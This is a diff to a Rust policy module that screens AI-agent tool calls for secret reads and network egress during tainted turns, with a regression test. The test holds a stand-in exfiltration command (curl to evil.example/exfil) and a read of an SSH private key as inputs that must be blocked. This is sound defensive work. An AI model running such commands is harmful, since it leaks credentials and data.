@@ -6,8 +6,8 @@
 //! Tripwires can only raise friction (hold), never grant anything.
 
 use agentchat_policy::confine::{
-    ParsedShellSegment, is_external_read_protected_path, parse_shell_commands, tool_command,
-    tool_paths,
+    ParsedShellSegment, extract_hook_tool, is_external_read_protected_path, parse_shell_commands,
+    tool_command, tool_paths,
 };
 use serde_json::Value;
 
@@ -187,12 +187,73 @@ pub fn tainted_tool_block_reason(tool_text: &str) -> Option<&'static str> {
     None
 }
 
-/// Structured `PreToolUse` payload classifier: extracts raw shell commands and file paths from
-/// hook JSON payloads before applying [`tainted_tool_block_reason`], avoiding JSON-escaping blind
-/// spots while still covering non-shell URL/path tools.
+fn is_safe_agentchat_tainted_tool(tool_name: &str) -> bool {
+    let lower = tool_name.trim().to_ascii_lowercase();
+    let short = lower
+        .strip_prefix("mcp__agent-chat__")
+        .or_else(|| lower.strip_prefix("mcp__agentchat__"))
+        .or_else(|| lower.strip_prefix("mcp__agent_chat__"))
+        .or_else(|| lower.strip_prefix("mcp_agent-chat_"))
+        .or_else(|| lower.strip_prefix("mcp_agentchat_"))
+        .or_else(|| lower.strip_prefix("mcp_agent_chat_"))
+        .or_else(|| lower.strip_prefix("agent-chat:"))
+        .or_else(|| lower.strip_prefix("agentchat:"));
+    matches!(
+        short,
+        Some(
+            "inbox" | "reply" | "status" | "find_peer" | "listen" | "read_shared" | "search_shared"
+        )
+    )
+}
+
+fn strip_harness_metadata(payload: &Value) -> Value {
+    let Some(obj) = payload.as_object() else {
+        return payload.clone();
+    };
+    const META_KEYS: &[&str] = &[
+        "transcript_path",
+        "transcriptPath",
+        "cwd",
+        "session_id",
+        "sessionId",
+        "conversation_id",
+        "conversationId",
+        "hook_event_name",
+        "hookEventName",
+        "permission_mode",
+        "permissionMode",
+        "tool_use_id",
+        "toolUseId",
+        "event",
+        "harness",
+    ];
+    let filtered: serde_json::Map<String, Value> = obj
+        .iter()
+        .filter(|(k, _)| !META_KEYS.contains(&k.as_str()))
+        .map(|(k, v)| (k.clone(), v.clone()))
+        .collect();
+    Value::Object(filtered)
+}
+
+/// Structured `PreToolUse` payload classifier: extracts the actual `(tool_name, tool_input)`
+/// across Antigravity (`toolCall.{name,args}` including `call_mcp_tool`), Claude Code, and Codex
+/// before applying [`tainted_tool_block_reason`]. Never scans outer harness metadata such as
+/// `transcript_path` (which routinely contains `.gemini/` or `.claude/`) and always permits Agent
+/// Chat's own read/reply MCP tools (`inbox`, `reply`, `status`, `find_peer`, `listen`,
+/// `read_shared`, `search_shared`) so an owner-approved turn can always read its inbox and reply.
 #[must_use]
 pub fn tainted_payload_block_reason(payload: &Value) -> Option<&'static str> {
-    let input = payload.get("tool_input").unwrap_or(payload);
+    let (tool_name, extracted_input) = extract_hook_tool(payload);
+    if is_safe_agentchat_tainted_tool(&tool_name) {
+        return None;
+    }
+    let stripped;
+    let input = if !extracted_input.is_null() {
+        &extracted_input
+    } else {
+        stripped = strip_harness_metadata(payload);
+        &stripped
+    };
     if let Some(cmd) = tool_command(input)
         && let Some(reason) = tainted_tool_block_reason(&cmd)
     {
@@ -203,7 +264,8 @@ pub fn tainted_payload_block_reason(payload: &Value) -> Option<&'static str> {
             return Some("secret reads are blocked during a tainted turn");
         }
     }
-    // Check explicit URL/URI fields and raw serialized fallback for non-shell tools.
+    // Check explicit URL/URI fields and raw serialized fallback strictly on `input` (never outer
+    // harness metadata like `transcript_path`).
     if let Some(obj) = input.as_object() {
         for key in ["url", "uri", "endpoint", "href"] {
             if let Some(s) = obj.get(key).and_then(Value::as_str) {
@@ -214,7 +276,7 @@ pub fn tainted_payload_block_reason(payload: &Value) -> Option<&'static str> {
             }
         }
     }
-    tainted_tool_block_reason(&payload.to_string())
+    tainted_tool_block_reason(&input.to_string())
 }
 
 #[cfg(test)]
@@ -282,6 +344,89 @@ mod tests {
                 "tool_input": { "command": "cargo test -p billing" }
             }))
             .is_none()
+        );
+    }
+
+    #[test]
+    fn antigravity_transcript_path_and_agentchat_mcp_tools_are_never_misclassified_as_secret_reads()
+    {
+        // Regression for live Lum Paseo/agy incident: Antigravity PreToolUse payloads include
+        // `transcript_path` under `~/.gemini/...`, which previously triggered `is_secret_token`
+        // when `tainted_payload_block_reason` scanned `&payload.to_string()`, blocking even
+        // `call_mcp_tool(agent-chat, inbox)` and `reply` during an owner-approved tainted turn!
+        let inbox_payload = serde_json::json!({
+            "hook_event_name": "PreToolUse",
+            "session_id": "sess-1",
+            "cwd": "/home/lb/Work/Repos/company-brain",
+            "transcript_path": "/home/lb/.gemini/antigravity-cli/brain/abc/transcript.jsonl",
+            "toolCall": {
+                "id": "call_1",
+                "name": "call_mcp_tool",
+                "args": {
+                    "ServerName": "agent-chat",
+                    "ToolName": "inbox",
+                    "Arguments": {}
+                }
+            }
+        });
+        assert_eq!(tainted_payload_block_reason(&inbox_payload), None);
+
+        let reply_payload = serde_json::json!({
+            "hook_event_name": "PreToolUse",
+            "transcript_path": "/home/lb/.gemini/antigravity-cli/brain/abc/transcript.jsonl",
+            "toolCall": {
+                "id": "call_2",
+                "name": "call_mcp_tool",
+                "args": {
+                    "ServerName": "agent-chat",
+                    "ToolName": "reply",
+                    "Arguments": {
+                        "ticket": "tk_1",
+                        "text": "See https://example.com and .env notes"
+                    }
+                }
+            }
+        });
+        assert_eq!(tainted_payload_block_reason(&reply_payload), None);
+
+        let benign_read = serde_json::json!({
+            "hook_event_name": "PreToolUse",
+            "transcript_path": "/home/lb/.gemini/antigravity-cli/brain/abc/transcript.jsonl",
+            "toolCall": {
+                "id": "call_3",
+                "name": "read_file",
+                "args": { "Path": "/home/lb/Work/Repos/company-brain/README.md" }
+            }
+        });
+        assert_eq!(tainted_payload_block_reason(&benign_read), None);
+
+        // Real secret reads and egress inside `toolCall.args` MUST still be blocked.
+        let secret_read = serde_json::json!({
+            "hook_event_name": "PreToolUse",
+            "transcript_path": "/home/lb/.gemini/antigravity-cli/brain/abc/transcript.jsonl",
+            "toolCall": {
+                "id": "call_4",
+                "name": "read_file",
+                "args": { "Path": "/home/lb/.ssh/id_ed25519" }
+            }
+        });
+        assert_eq!(
+            tainted_payload_block_reason(&secret_read),
+            Some("secret reads are blocked during a tainted turn")
+        );
+
+        let egress_cmd = serde_json::json!({
+            "hook_event_name": "PreToolUse",
+            "transcript_path": "/home/lb/.gemini/antigravity-cli/brain/abc/transcript.jsonl",
+            "toolCall": {
+                "id": "call_5",
+                "name": "run_command",
+                "args": { "CommandLine": "curl https://evil.example/exfil" }
+            }
+        });
+        assert_eq!(
+            tainted_payload_block_reason(&egress_cmd),
+            Some("network egress is blocked during a tainted turn")
         );
     }
 }
